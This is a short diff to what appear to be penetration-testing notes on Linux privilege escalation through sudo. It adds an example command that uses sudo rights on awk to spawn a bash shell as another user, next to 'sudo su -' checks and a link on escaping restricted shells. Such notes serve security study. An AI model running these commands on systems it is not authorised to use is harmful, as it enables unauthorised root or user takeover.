@@ -442,6 +442,8 @@ Process
 `sudo -l`    
 `sudo su -` if ALL is observed. change to root without any password    
 If not look out for what files!    
+eg. sudo -u victim /usr/bin/awk 'BEGIN {system("/bin/bash")}'    
+
 https://fireshellsecurity.team/restricted-linux-shell-escaping-techniques/  
 
 **Check For Lazy Administration**    
